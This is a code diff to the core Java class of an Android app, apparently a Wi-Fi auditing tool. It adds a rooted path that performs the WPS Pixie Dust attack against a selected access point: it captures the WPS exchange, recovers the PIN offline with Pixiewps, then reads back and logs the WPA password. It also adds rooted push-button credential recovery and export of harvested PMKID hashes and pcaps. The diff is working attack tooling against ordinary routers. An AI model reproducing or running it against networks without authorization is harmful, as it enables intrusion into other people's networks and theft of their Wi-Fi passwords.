@@ -45,6 +45,7 @@ import ma.pixiedust.app.core.Data.DriverStep;
 import ma.pixiedust.app.core.Data.ScanOutcome;
 import ma.pixiedust.app.core.Data.Stage;
 import ma.pixiedust.app.core.Data.Verify;
+import ma.pixiedust.app.usb.Adapters;
 import ma.pixiedust.app.usb.UsbOtg;
 
 /**
@@ -70,6 +71,13 @@ public final class Repo {
     }
 
     private static final Pattern SUGGESTED = Pattern.compile("suggested:\\s*([^)]+)");
+
+    /**
+     * Default search window for the rooted run, in seconds. OneShot's own wait
+     * is short because the exchange answers within a second or two on a healthy
+     * AP; a longer window only spends the router's WPS budget.
+     */
+    private static final int ROOT_WAIT_SECONDS = 8;
 
     private final Context context;
     private final Prefs prefs;
@@ -134,8 +142,14 @@ public final class Repo {
     private volatile boolean sessionOpen;
     private volatile String sessionKey;
     private volatile DriverOverride sessionOverride;
+    /** True when the last accepted list came from the phone's own radio. */
+    private volatile boolean lastScanRoot;
+    /** In "ask" mode: whether the user picked root for this app session. */
+    private volatile boolean rootSessionAllowed;
     private volatile Future<?> running;
     private volatile String lastChannelSource = "scan";
+    /** Last ZeroCD eject attempt per stub device, so repeated taps cannot spin. */
+    private final Map<String, Long> zeroCdEjectAt = new HashMap<>();
 
     private final Runnable ticker = new Runnable() {
         @Override
@@ -148,9 +162,14 @@ public final class Repo {
                     } else {
                         countdown = prefs.refreshInterval();
                         if (prefs.autoRefresh()) {
-                            UsbDevice device = usb.findAttached();
+                            UsbDevice device = usb.findAdapter();
                             if (device != null && usb.hasPermission(device)) {
                                 triggerScan(false);
+                            } else if (device == null && rootAllowedNow()) {
+                                RootRadio.Status root = RootRadio.cached();
+                                if (root != null && root.wpsReady()) {
+                                    triggerScan(false);
+                                }
                             }
                         }
                     }
@@ -167,7 +186,9 @@ public final class Repo {
         this.usb = usb;
         this.prefs = prefs;
         this.history = new HistoryStore(this.context);
+        RootRadio.setLibraryDir(nativeLibDir());
         usb.setDetachListener(this::handleUsbDetached);
+        usb.setAttachListener(this::fire);
     }
 
     // ---------------------------------------------------------------- listeners
@@ -183,9 +204,18 @@ public final class Repo {
     }
 
     public void start() {
-        engineAvailable = bridge.isAvailable();
         main.post(ticker);
-        engine.submit(this::logLibusbSelfTest);
+        // Python startup and the libusb self-test both run on the engine thread
+        // so the main thread never waits for native library loading.
+        engine.submit(() -> {
+            engineAvailable = bridge.isAvailable();
+            String pyFailure = PythonRuntime.failure();
+            if (!engineAvailable && pyFailure != null) {
+                addLog("Engine startup failed: " + pyFailure);
+                fire();
+            }
+            logLibusbSelfTest();
+        });
     }
 
     /** Logs whether the bundled libusb loads, so a packaging problem is visible in logcat. */
@@ -209,6 +239,7 @@ public final class Repo {
 
     public void clearError() {
         error = null;
+        PythonRuntime.retry();
         fire();
     }
 
@@ -239,57 +270,83 @@ public final class Repo {
         Future<?> task = engine.submit(() -> {
             try {
                 float timeout = prefs.scanTimeout();
-                if (!connectAdapter(null, awaitPermission)) {
+                boolean ejected = false;
+                if (usb.findAdapter() == null) {
+                    UsbDevice attached = usb.findAttached();
+                    if (attached != null) {
+                        if (Adapters.isZeroCdStub(attached.getVendorId(), attached.getProductId())) {
+                            if (!tryEjectZeroCd(attached, awaitPermission)) {
+                                return;
+                            }
+                            ejected = true;
+                            if (waitForAdapter(8000L) == null) {
+                                error = PixieError.of(PixieError.Kind.ZEROCD,
+                                        "ZeroCD stub " + deviceTag(attached)
+                                                + " did not re-enumerate as Wi-Fi");
+                                return;
+                            }
+                        } else if (override() == null) {
+                            // An unsupported USB device is plugged in. Report it
+                            // instead of falling into the root path; a manual
+                            // chipset override may still try to drive it below.
+                            closeSession();
+                            adapterDescription = "";
+                            error = PixieError.of(PixieError.Kind.NO_DRIVER,
+                                    "unsupported USB device " + deviceTag(attached));
+                            return;
+                        }
+                    } else {
+                        // No USB device attached: use the phone's own Wi-Fi only
+                        // when root is allowed. A phone without root falls back
+                        // to the neutral empty state, never a root-required card.
+                        if (!rootAllowedNow()) {
+                            applyNoAdapter();
+                            return;
+                        }
+                        RootRadio.Status root = rootStatusForScan();
+                        if (root == null || !root.root) {
+                            applyNoAdapter();
+                            return;
+                        }
+                        if (RootWifi.ensureWifiOn(context, this::addLog)) {
+                            // Wi-Fi was off: re-probe so the station interface
+                            // and control socket are discovered now that it is on.
+                            RootRadio.forget();
+                            root = RootRadio.probe();
+                        }
+                        if (root == null || !root.wpsReady()) {
+                            // Root was granted, so the missing piece is the
+                            // supplicant helper or the station interface.
+                            error = PixieError.of(PixieError.Kind.WPS_UNSUPPORTED,
+                                    "root granted, supplicant not usable: " + root.detail);
+                            return;
+                        }
+                        if (android.os.Build.VERSION.SDK_INT <= 22) {
+                            // Android 5.x: no wpa_cli, and the stock supplicant
+                            // refuses root-created sockets, so the framework
+                            // scan is the primary source; the supplicant is a
+                            // second source when it answers.
+                            ScanOutcome framed = RootWifi.scanFramework(
+                                    context, (int) timeout, this::addLog);
+                            if (framed.aps.isEmpty()) {
+                                ScanOutcome supplicant = RootWifi.scan(
+                                        Math.min(6, (int) timeout), this::addLog);
+                                if (!supplicant.aps.isEmpty()) {
+                                    framed = supplicant;
+                                }
+                            }
+                            applyScan(framed);
+                            return;
+                        }
+                        applyScan(RootWifi.scan((int) timeout, this::addLog));
+                        return;
+                    }
+                }
+                if (!connectAdapter(null, awaitPermission || ejected)) {
                     return;
                 }
-                ScanOutcome outcome = bridge.scan(timeout, true,
-                        line -> handleStreamedLog(line, null, null));
-                lastScan = outcome;
-
-                // Every access point the radio hears is listed, weak or far ones
-                // included: no WPS-only filter and no signal cut-off.
-                List<AccessPoint> sorted = new ArrayList<>(outcome.aps);
-                // A faint network is not decoded in every pass. Carry over what
-                // the previous pass saw so a distant AP does not blink out and
-                // back in between scans; it disappears once two passes miss it.
-                Set<String> heard = new HashSet<>();
-                for (AccessPoint ap : sorted) {
-                    heard.add(ap.bssid);
-                    misses.remove(ap.bssid);
-                }
-                if (!accessPoints.isEmpty()) {
-                    for (AccessPoint old : accessPoints) {
-                        if (heard.contains(old.bssid)) {
-                            continue;
-                        }
-                        Integer missed = misses.get(old.bssid);
-                        int count = missed == null ? 0 : missed;
-                        if (count >= 2) {
-                            // Two passes without hearing it: really gone.
-                            misses.remove(old.bssid);
-                            continue;
-                        }
-                        misses.put(old.bssid, count + 1);
-                        sorted.add(old);
-                    }
-                }
-                // Strongest signal first, exactly as requested; the MAC keeps the
-                // order stable between two equal readings.
-                mergeKnownDeviceInfo(sorted);
-                Collections.sort(sorted, (a, b) -> {
-                    int bySignal = Integer.compare(b.rssi, a.rssi);
-                    if (bySignal != 0) {
-                        return bySignal;
-                    }
-                    return a.bssid.compareTo(b.bssid);
-                });
-                accessPoints = sorted;
-
-                if (outcome.aps.isEmpty()) {
-                    error = emptyScanError(outcome);
-                } else {
-                    error = null;
-                }
+                applyScan(bridge.scan(timeout, true,
+                        line -> handleStreamedLog(line, null, null)));
             } catch (Throwable t) {
                 closeSession();
                 error = mapError(message(t));
@@ -300,6 +357,193 @@ public final class Repo {
             }
         });
         running = task;
+    }
+
+    /** Neutral "nothing to scan" state: no error card, no root wording. */
+    private void applyNoAdapter() {
+        closeSession();
+        adapterDescription = "";
+        ScanOutcome empty = new ScanOutcome();
+        empty.diagnostic = "no_adapter";
+        lastScan = empty;
+        lastScanRoot = false;
+        accessPoints = new ArrayList<>();
+        misses.clear();
+        error = null;
+    }
+
+    /**
+     * Cached root capability, probed on demand. A granted root whose Wi-Fi was
+     * off during the probe is retried once (station interface/socket absent).
+     * A phone without root stays cached as such and never shows a root error.
+     */
+    private RootRadio.Status rootStatusForScan() {
+        RootRadio.Status root = RootRadio.cached();
+        if (root != null && !RootRadio.stale()) {
+            return root;
+        }
+        root = RootRadio.probe();
+        if (root != null && root.root && !root.wpsReady()) {
+            RootRadio.forget();
+            root = RootRadio.probe();
+        }
+        return root;
+    }
+
+    /** True when the phone's own Wi-Fi may be used right now. */
+    public boolean rootAllowedNow() {
+        String mode = prefs.rootMode();
+        if (Prefs.ROOT_MODE_ROOT.equals(mode)) {
+            return true;
+        }
+        if (Prefs.ROOT_MODE_OTG.equals(mode)) {
+            return false;
+        }
+        return rootSessionAllowed;
+    }
+
+    /** Remembers the answer given in the "root or OTG?" dialog for this session. */
+    public void setRootSessionAllowed(boolean allowed) {
+        rootSessionAllowed = allowed;
+    }
+
+    /**
+     * Drops everything that came from the phone's own radio: cached root probe,
+     * supplicant helper state and root-sourced rows. Called when the mode is
+     * changed in Settings or when the user picks OTG in the entry dialog.
+     */
+    public void resetRootState() {
+        RootRadio.forget();
+        RootWifi.forget();
+        if (lastScanRoot) {
+            lastScanRoot = false;
+            accessPoints = new ArrayList<>();
+            misses.clear();
+        }
+        if (error != null && (error.kind == PixieError.Kind.ROOT_UNAVAILABLE
+                || error.kind == PixieError.Kind.SUPPLICANT_FAILED
+                || error.kind == PixieError.Kind.WPS_UNSUPPORTED)) {
+            error = null;
+        }
+        fire();
+    }
+
+    /** Tries the ZeroCD eject once per burst; permission is requested when allowed. */
+    private boolean tryEjectZeroCd(UsbDevice stub, boolean awaitPermission) {
+        String tag = deviceTag(stub);
+        if (!usb.hasPermission(stub)) {
+            if (!awaitPermission) {
+                error = PixieError.of(PixieError.Kind.ZEROCD,
+                        "ZeroCD stub " + tag + " needs USB permission to eject");
+                return false;
+            }
+            if (!usb.awaitPermission(stub, 15_000L)) {
+                error = PixieError.of(PixieError.Kind.USB_PERMISSION,
+                        "ZeroCD stub " + tag + " permission denied");
+                return false;
+            }
+        }
+        long now = System.currentTimeMillis();
+        Long last = zeroCdEjectAt.get(tag);
+        if (last != null && now - last < 5_000L) {
+            return true;
+        }
+        if (!usb.ejectZeroCd(stub)) {
+            error = PixieError.of(PixieError.Kind.ZEROCD,
+                    "ZeroCD eject failed for " + tag);
+            return false;
+        }
+        zeroCdEjectAt.put(tag, now);
+        addLog("ZeroCD: ejected stub " + tag);
+        return true;
+    }
+
+    /** Waits for the stub to re-enumerate as a real supported Wi-Fi adapter. */
+    private UsbDevice waitForAdapter(long timeoutMs) {
+        long deadline = System.currentTimeMillis() + timeoutMs;
+        while (true) {
+            UsbDevice adapter = usb.findAdapter();
+            if (adapter != null) {
+                return adapter;
+            }
+            if (System.currentTimeMillis() >= deadline) {
+                return null;
+            }
+            try {
+                Thread.sleep(250L);
+            } catch (InterruptedException e) {
+                Thread.currentThread().interrupt();
+                return null;
+            }
+        }
+    }
+
+    private static String deviceTag(UsbDevice device) {
+        if (device == null) {
+            return "none";
+        }
+        return String.format(Locale.US, "%04x:%04x %s",
+                device.getVendorId(), device.getProductId(), device.getDeviceName());
+    }
+
+    /**
+     * Merges one scan into the visible list: carry-over for faint APs, strongest
+     * first, vendor/model cache filled in.
+     */
+    private void applyScan(ScanOutcome outcome) {
+        lastScan = outcome;
+        // A phone-radio row and an adapter row mean different capabilities, so
+        // never carry one list over into the other.
+        if (outcome.rootRadio != lastScanRoot) {
+            lastScanRoot = outcome.rootRadio;
+            accessPoints = new ArrayList<>();
+            misses.clear();
+        }
+
+        // Every access point the radio hears is listed, weak or far ones
+        // included: no WPS-only filter and no signal cut-off.
+        List<AccessPoint> sorted = new ArrayList<>(outcome.aps);
+        // A faint network is not decoded in every pass. Carry over what
+        // the previous pass saw so a distant AP does not blink out and
+        // back in between scans; it disappears once two passes miss it.
+        Set<String> heard = new HashSet<>();
+        for (AccessPoint ap : sorted) {
+            heard.add(ap.bssid);
+            misses.remove(ap.bssid);
+        }
+        if (!accessPoints.isEmpty()) {
+            for (AccessPoint old : accessPoints) {
+                if (heard.contains(old.bssid)) {
+                    continue;
+                }
+                Integer missed = misses.get(old.bssid);
+                int count = missed == null ? 0 : missed;
+                if (count >= 2) {
+                    // Two passes without hearing it: really gone.
+                    misses.remove(old.bssid);
+                    continue;
+                }
+                misses.put(old.bssid, count + 1);
+                sorted.add(old);
+            }
+        }
+        // Strongest signal first, exactly as requested; the MAC keeps the
+        // order stable between two equal readings.
+        mergeKnownDeviceInfo(sorted);
+        Collections.sort(sorted, (a, b) -> {
+            int bySignal = Integer.compare(b.rssi, a.rssi);
+            if (bySignal != 0) {
+                return bySignal;
+            }
+            return a.bssid.compareTo(b.bssid);
+        });
+        accessPoints = sorted;
+
+        if (outcome.aps.isEmpty()) {
+            error = emptyScanError(outcome);
+        } else {
+            error = null;
+        }
     }
 
     /**
@@ -350,6 +594,13 @@ public final class Repo {
 
     public void startAttack(AccessPoint accessPoint, boolean deep, boolean autoVerify) {
         if (auditing) {
+            return;
+        }
+        if (accessPoint != null && accessPoint.rootRadio) {
+            if (!rootAllowedNow()) {
+                return;
+            }
+            startRootAttack(accessPoint, deep);
             return;
         }
         cancelCurrent();
@@ -458,8 +709,204 @@ public final class Repo {
         running = task;
     }
 
+    /**
+     * OneShot on the phone's own radio, under root. Ported from kimocoder's
+     * {@code oneshot.py}: the chip has no monitor mode, but the supplicant can
+     * play registrar. Capture M1-M3 with a reserve PIN, solve the PIN offline,
+     * then repeat the exchange with the real PIN and read the PSK back. No
+     * adapter is opened and no monitor interface is used.
+     */
+    public void startRootAttack(final AccessPoint accessPoint, final boolean deep) {
+        cancelCurrent();
+        target = accessPoint;
+        attacking = true;
+        stage = Stage.CAPTURE;
+        attackAnnounced = false;
+        logs.clear();
+        capture = null;
+        crack = null;
+        verify = null;
+        error = null;
+        fire();
+
+        Future<?> task = engine.submit(() -> {
+            try {
+                // OneShot announces the chosen BSS with this exact line.
+                addLog("[INFO] Selected AP: " + accessPoint.bssid);
+
+                // The offline stack imports once; do it during the exchange.
+                Thread warm = new Thread(bridge::rootPrepare, "pixie-warm");
+                warm.setDaemon(true);
+                warm.start();
+
+                setStage(Stage.CAPTURE);
+                OneShot.CaptureRun files = OneShot.capture(
+                        accessPoint.bssid, ROOT_WAIT_SECONDS, this::addLog, nativeLibDir(),
+                        oneshotFolder());
+                if (!files.ok) {
+                    error = PixieError.of(rootErrorKind(files.error), files.error);
+                    setStage(Stage.FAILED);
+                    addLog("[ERROR] " + safe(files.error));
+                    return;
+                }
+
+                // Same key dump OneShot prints from its pipe. logcat clips the
+                // 192-byte DH keys, so the pcap fills them in first.
+                Bridge.WpsFields wsc = bridge.rootFields(
+                        files.pcap, files.log, accessPoint.bssid);
+                if (wsc.ok) {
+                    addLog("[PARAM] E-Nonce: " + wsc.eNonce);
+                    addLog("[PARAM] PKE: " + wsc.pke);
+                    addLog("[PARAM] PKR: " + wsc.pkr);
+                    addLog("[PARAM] AuthKey: " + wsc.authKey);
+                    addLog("[PARAM] E-Hash1: " + wsc.eHash1);
+                    addLog("[PARAM] E-Hash2: " + wsc.eHash2);
+                }
+
+                setStage(Stage.OFFLINE);
+                addLog("[INFO] Running Pixiewps…");
+                AutoOutcome outcome = bridge.rootRecover(
+                        files.pcap, files.log, accessPoint.bssid, deep);
+                capture = outcome.capture;
+                crack = outcome.crack;
+
+                if (!outcome.pinRecovered || crack == null
+                        || crack.pin == null || crack.pin.isEmpty()) {
+                    String detail = safe(outcome.error);
+                    error = PixieError.of(PixieError.Kind.OFFLINE_CRACK,
+                            detail.isEmpty() ? "PIN not found in this exchange" : detail);
+                    setStage(Stage.FAILED);
+                    addLog("[ERROR] " + error.detail);
+                    return;
+                }
+
+                final String pin = crack.pin;
+                scrubSecrets(pin, null);
+                addLog("[OK] WPS pin: '" + pin + "'");
+
+                // A completed exchange already carried the Network Key: no need
+                // to spend a second slot of the AP's WPS budget.
+                if (outcome.verify != null && outcome.verify.hasPsk()) {
+                    Verify result = outcome.verify;
+                    result.pin = pin;
+                    result.attempted = true;
+                    result.ssid = accessPoint.ssid;
+                    result.pinOk = true;
+                    result.statusCode = "psk_in_capture";
+                    result.detail = "PSK read from the WPS exchange";
+                    verify = result;
+                    scrubSecrets(pin, result.psk);
+                    recordCredentials(accessPoint, pin, result.psk);
+                    addLog("[OK] WPS PIN: '" + pin + "'");
+                    addLog("[OK] WPA PSK: '" + result.psk + "'");
+                    addLog("[OK] AP SSID: '" + accessPoint.displayName("") + "'");
+                    // The capture left the private supplicant running; hand the
+                    // radio back before this run ends.
+                    OneShot.restore();
+                    setStage(Stage.DONE);
+                    return;
+                }
+
+                setStage(Stage.VERIFY);
+                OneShot.VerifyRun live = OneShot.verify(
+                        accessPoint.bssid, pin, ROOT_WAIT_SECONDS, this::addLog, nativeLibDir(),
+                        oneshotFolder());
+
+                Verify result = new Verify();
+                result.pin = pin;
+                result.attempted = true;
+                result.ssid = accessPoint.ssid;
+                result.statusCode = live.status;
+                result.detail = live.ok
+                        ? "PSK read from the rooted supplicant"
+                        : safe(live.error);
+                if (live.ok && live.psk != null && !live.psk.isEmpty()) {
+                    result.ok = true;
+                    result.pinOk = true;
+                    result.psk = live.psk;
+                    verify = result;
+                    scrubSecrets(pin, live.psk);
+                    recordCredentials(accessPoint, pin, live.psk);
+                    addLog("[OK] WPS PIN: '" + pin + "'");
+                    addLog("[OK] WPA PSK: '" + live.psk + "'");
+                    addLog("[OK] AP SSID: '" + accessPoint.displayName("") + "'");
+                } else {
+                    verify = result;
+                    recordCredentials(accessPoint, pin, "");
+                    String problem = safe(live.error);
+                    if (problem.isEmpty()) {
+                        problem = safe(live.status);
+                    }
+                    addLog("[ERROR] the live check returned no password (" + problem + ")");
+                    // The PIN is real but the AP sent no credential. The screen
+                    // must say so instead of a green "done" with an empty key.
+                    error = PixieError.of(rootErrorKind(problem), problem);
+                    setStage(Stage.FAILED);
+                    return;
+                }
+                setStage(Stage.DONE);
+            } catch (Throwable t) {
+                addLog("[ERROR] " + message(t));
+                error = PixieError.of(PixieError.Kind.INTERNAL, message(t));
+                setStage(Stage.FAILED);
+            } finally {
+                if (stage != Stage.DONE) {
+                    // A failed run must never leave the phone's own Wi-Fi off.
+                    OneShot.restore();
+                }
+                attacking = false;
+                fire();
+            }
+        });
+        running = task;
+    }
+
+    private static PixieError.Kind rootErrorKind(String detail) {
+        String lower = detail == null ? "" : detail.toLowerCase(Locale.US);
+        if (lower.contains("locked")) {
+            return PixieError.Kind.WPS_LOCKED;
+        }
+        // The PIN itself was refused: a second WPS attempt with the same value
+        // cannot help, so the UI must say rejected, not "timed out".
+        if (lower.contains("rejected")) {
+            return PixieError.Kind.VERIFY_REJECTED;
+        }
+        // The exchange finished but the phone found no Network Key: the PIN is
+        // good, the credential was not parsed (or not sent).
+        if (lower.contains("network key")) {
+            return PixieError.Kind.PIN_OK_NO_CREDENTIAL;
+        }
+        // No key and no useful exchange: nothing proved the PIN.
+        if (lower.contains("no_psk") || lower.contains("did not answer")) {
+            return PixieError.Kind.VERIFY_TIMEOUT;
+        }
+        if (lower.contains("scan") || lower.contains("answer")) {
+            return PixieError.Kind.SCAN_EMPTY;
+        }
+        if (lower.contains("capture could not start") || lower.contains("interface was down")) {
+            return PixieError.Kind.ROOT_UNAVAILABLE;
+        }
+        if (lower.contains("no wps") || lower.contains("without wps")) {
+            return PixieError.Kind.WPS_UNSUPPORTED;
+        }
+        // Root is already granted here; a supplicant that refused to start is
+        // its own problem, not a missing Magisk grant.
+        if (lower.contains("supplicant")) {
+            return PixieError.Kind.SUPPLICANT_FAILED;
+        }
+        if (lower.contains("binary") || lower.contains("wpa_cli")
+                || lower.contains("tcpdump") || lower.contains("wrapped")) {
+            return PixieError.Kind.ROOT_UNAVAILABLE;
+        }
+        return PixieError.Kind.INTERNAL;
+    }
+
     public void verifyPin(AccessPoint accessPoint, String pin) {
         if (accessPoint == null || pin == null || pin.isEmpty() || auditing) {
+            return;
+        }
+        if (accessPoint.rootRadio) {
+            verifyRootPin(accessPoint, pin);
             return;
         }
         attacking = true;
@@ -515,6 +962,73 @@ public final class Repo {
                 error = PixieError.of(PixieError.Kind.INTERNAL, message(t));
                 setStage(Stage.FAILED);
             } finally {
+                attacking = false;
+                fire();
+            }
+        });
+        running = task;
+    }
+
+    /** One WPS transaction on the phone's own radio to obtain the PSK. */
+    public void verifyRootPin(final AccessPoint accessPoint, final String pin) {
+        if (accessPoint == null || pin == null || pin.isEmpty() || auditing
+                || !rootAllowedNow()) {
+            return;
+        }
+        cancelCurrent();
+        attacking = true;
+        setStage(Stage.VERIFY);
+        error = null;
+        fire();
+
+        Future<?> task = engine.submit(() -> {
+            try {
+                addLog("[INFO] Target: " + accessPoint.displayName("(hidden)")
+                        + " (" + accessPoint.bssid + ")");
+                OneShot.VerifyRun live = OneShot.verify(
+                        accessPoint.bssid, pin, ROOT_WAIT_SECONDS, this::addLog, nativeLibDir(),
+                        oneshotFolder());
+                Verify result = new Verify();
+                result.pin = pin;
+                result.attempted = true;
+                result.ssid = accessPoint.ssid;
+                result.statusCode = live.status;
+                result.detail = live.ok ? "PSK read from the rooted supplicant" : safe(live.error);
+                if (live.ok && live.psk != null && !live.psk.isEmpty()) {
+                    result.ok = true;
+                    result.pinOk = true;
+                    result.psk = live.psk;
+                    verify = result;
+                    scrubSecrets(pin, live.psk);
+                    recordCredentials(accessPoint, pin, live.psk);
+                    addLog("[OK] WPS PIN: '" + pin + "'");
+                    addLog("[OK] WPA PSK: '" + live.psk + "'");
+                    addLog("[OK] AP SSID: '" + accessPoint.displayName("") + "'");
+                    setStage(Stage.DONE);
+                } else {
+                    verify = result;
+                    addLog("[ERROR] " + safe(live.error));
+                    String problem = safe(live.error);
+                    error = PixieError.of("-".equals(problem)
+                            ? PixieError.Kind.VERIFY_TIMEOUT : rootErrorKind(problem), problem);
+                    setStage(Stage.FAILED);
+                }
+            } catch (Throwable t) {
+                Verify failed = new Verify();
+                failed.pin = pin;
+                failed.detail = message(t);
+                failed.statusCode = "internal_error";
+                verify = failed;
+                error = PixieError.of(PixieError.Kind.INTERNAL, message(t));
+                setStage(Stage.FAILED);
+            } finally {
+                // The script restores Wi-Fi on every exit path, but a failure
+                // before it starts (root lost, shell missing) would leave the
+                // framework supplicant frozen.  restore() is a cheap no-op when
+                // the stock service and its socket are already healthy.
+                if (stage != Stage.DONE) {
+                    OneShot.restore();
+                }
                 attacking = false;
                 fire();
             }
@@ -803,7 +1317,7 @@ public final class Repo {
             try {
                 addLog("PBC WPS: " + accessPoint.bssid
                         + "  ch " + accessPoint.channel);
-                addLog("One attempt: press the router's WPS button before starting, then wait.");
+                addLog("Press the router's WPS button before starting, then wait.");
                 if (!connectAdapter(null, true)) {
                     return;
                 }
@@ -817,6 +1331,52 @@ public final class Repo {
                 if (!result.error.isEmpty()) {
                     error = mapError(result.error);
                     addLog("PBC WPS error: " + result.error);
+                } else if (result.ok) {
+                    addLog("Password recovered. It is shown on screen and never uploaded.");
+                } else {
+                    addLog("No PSK: " + (result.detail.isEmpty()
+                            ? "no WPS button window answered."
+                            : result.detail));
+                }
+            } catch (Throwable t) {
+                Data.Pbc failed = new Data.Pbc();
+                failed.error = message(t);
+                pbc = failed;
+                error = mapError(message(t));
+                addLog("PBC WPS error: " + message(t));
+            } finally {
+                endAudit();
+            }
+        });
+        running = task;
+    }
+
+    /**
+     * WPS Push-Button on the phone's own radio, through the rooted
+     * {@code wpa_supplicant}. No adapter and no monitor mode: one bounded
+     * exchange, then the PSK is read back from the supplicant.
+     */
+    public void runRootPbc(final AccessPoint accessPoint) {
+        if (!rootAllowedNow()) {
+            return;
+        }
+        if (!beginAudit(accessPoint, "pbc")) {
+            return;
+        }
+        Future<?> task = engine.submit(() -> {
+            try {
+                addLog("PBC WPS on the phone's Wi-Fi (root): " + accessPoint.bssid
+                        + "  ch " + accessPoint.channel);
+                addLog("Press the router's WPS button before starting, then wait.");
+                Data.Pbc result = RootWifi.pbc(
+                        accessPoint.bssid,
+                        accessPoint.ssid,
+                        60f,
+                        this::addLog);
+                pbc = result;
+                if (!result.error.isEmpty()) {
+                    addLog("PBC WPS error: " + result.error);
+                    error = mapError(result.error);
                 } else if (result.ok) {
                     addLog("Password recovered. It is shown on screen and never uploaded.");
                 } else {
@@ -928,22 +1488,36 @@ public final class Repo {
     }
 
     /**
-     * Copies the harvested hash into {@code Download/<folder>/hc22000}. On any
-     * failure the private path is kept and shown, never a save that did not happen.
+     * Copies the harvested hash into {@code Download/<folder>/hc22000} and the
+     * pcap (beacon + M1) into {@code Download/<folder>/pcap}. On any failure
+     * the private path is kept and shown, never a save that did not happen.
      */
     private void publishPmkid(Data.Pmkid result) {
         File src = new File(result.path);
-        if (!src.isFile()) {
+        if (src.isFile()) {
+            Published published = publishFile(src, "application/octet-stream", "hc22000");
+            if (published != null) {
+                result.publicPath = published.path;
+                result.publicUri = published.uri;
+                if (src.delete()) {
+                    result.path = published.path;
+                }
+            }
+        }
+        if (result.pcapPath == null || result.pcapPath.trim().isEmpty()) {
             return;
         }
-        Published published = publishFile(src, "application/octet-stream", "hc22000");
-        if (published == null) {
+        File pcap = new File(result.pcapPath);
+        if (!pcap.isFile()) {
             return;
         }
-        result.publicPath = published.path;
-        result.publicUri = published.uri;
-        if (src.delete()) {
-            result.path = published.path;
+        Published published = publishFile(pcap, "application/vnd.tcpdump.pcap", "pcap");
+        if (published != null) {
+            result.publicPcapPath = published.path;
+            result.publicPcapUri = published.uri;
+            if (pcap.delete()) {
+                result.pcapPath = published.path;
+            }
         }
     }
 
@@ -952,7 +1526,7 @@ public final class Repo {
         return new File(context.getCacheDir(), "handshake").getAbsolutePath();
     }
 
-    /** Default folder name shown in the UI: Download/Hanshake. */
+    /** Default folder name shown in the UI: Download/Handshake. */
     public static final String HANDSHAKE_FOLDER_NAME = Prefs.DEFAULT_HANDSHAKE_FOLDER;
 
     /**
@@ -1209,6 +1783,7 @@ public final class Repo {
         entry.model = ap == null ? "" : ap.model;
         entry.channel = ap == null ? 0 : ap.channel;
         entry.path = handshake.displayPath();
+        entry.uri = handshake.publicUri == null ? "" : handshake.publicUri;
         entry.frames = handshake.frames;
         entry.clients = handshake.clients;
         entry.complete = handshake.complete;
@@ -1332,11 +1907,23 @@ public final class Repo {
     // ------------------------------------------------------------------ session
 
     private boolean connectAdapter(DriverOverride override, boolean awaitPermission) {
-        UsbDevice device = usb.findAttached();
+        DriverOverride effective = override != null ? override : prefs.driverOverride();
+        if (effective != null && !effective.isManual()) {
+            effective = null;
+        }
+        // Only a supported adapter is opened automatically. An unknown device
+        // is tried only when the user explicitly forced a chipset in Settings.
+        UsbDevice device = effective != null ? usb.findAttached() : usb.findAdapter();
         if (device == null) {
             closeSession();
             adapterDescription = "";
-            error = PixieError.of(PixieError.Kind.NO_DEVICE);
+            UsbDevice unknown = effective == null ? usb.findAttached() : null;
+            if (unknown != null) {
+                error = PixieError.of(PixieError.Kind.NO_DRIVER,
+                        "unsupported USB device " + deviceTag(unknown));
+            } else {
+                error = PixieError.of(PixieError.Kind.NO_DEVICE);
+            }
             fire();
             return false;
         }
@@ -1354,9 +1941,14 @@ public final class Repo {
             }
         }
 
-        DriverOverride effective = override != null ? override : prefs.driverOverride();
-        if (effective != null && !effective.isManual()) {
-            effective = null;
+        try {
+            PythonRuntime.ensureStarted();
+        } catch (Throwable t) {
+            adapterDescription = "";
+            String detail = t.getMessage() == null ? t.getClass().getSimpleName() : t.getMessage();
+            error = mapError("bringup_failed: " + detail);
+            fire();
+            return false;
         }
 
         String key = device.getVendorId() + ":" + device.getProductId() + ":" + device.getDeviceName();
@@ -1571,10 +2163,25 @@ public final class Repo {
         }
         main.post(() -> {
             for (int i = 0; i < logs.size(); i++) {
-                logs.set(i, redact(logs.get(i), pin, psk));
+                String line = logs.get(i);
+                if (isTranscriptResult(line)) {
+                    continue;
+                }
+                logs.set(i, redact(line, pin, psk));
             }
             postState();
         });
+    }
+
+    /**
+     * Result lines the OneShot transcript prints on purpose. Everything else in
+     * the log keeps the PIN and the PSK masked.
+     */
+    private static boolean isTranscriptResult(String line) {
+        return line != null && (line.startsWith("[OK] WPS pin: '")
+                || line.startsWith("[OK] WPS PIN: '")
+                || line.startsWith("[OK] WPA PSK: '")
+                || line.startsWith("[INFO] Trying PIN '"));
     }
 
     private static String redact(String text, String pin, String psk) {
@@ -1592,6 +2199,9 @@ public final class Repo {
 
     public PixieError mapError(String raw) {
         String lower = raw == null ? "" : raw.toLowerCase(Locale.US);
+        if (lower.contains("python engine could not") || lower.contains("python startup failed")) {
+            return PixieError.of(PixieError.Kind.ENGINE_START, raw);
+        }
         if (lower.contains("permission")) {
             return PixieError.of(PixieError.Kind.USB_PERMISSION, raw);
         }
@@ -1752,6 +2362,29 @@ public final class Repo {
     private String nativeLibDir() {
         String dir = context.getApplicationInfo().nativeLibraryDir;
         return dir == null ? "" : dir;
+    }
+
+    /**
+     * Private folder for the root exchange artifacts. They cannot live under
+     * /data/local/tmp: SELinux stops an unprivileged app from reading files
+     * there on Android 9+, so the transcript and the offline parser would see
+     * an empty capture even when the supplicant succeeded.
+     */
+    private String oneshotFolder() {
+        File dir = new File(context.getCacheDir(), "oneshot");
+        if (!dir.isDirectory() && !dir.mkdirs()) {
+            return "";
+        }
+        File[] stale = dir.listFiles();
+        if (stale != null) {
+            long cutoff = System.currentTimeMillis() - 24L * 60L * 60L * 1000L;
+            for (File file : stale) {
+                if (file.isFile() && file.lastModified() < cutoff) {
+                    file.delete();
+                }
+            }
+        }
+        return dir.getAbsolutePath();
     }
 
     private static String message(Throwable throwable) {
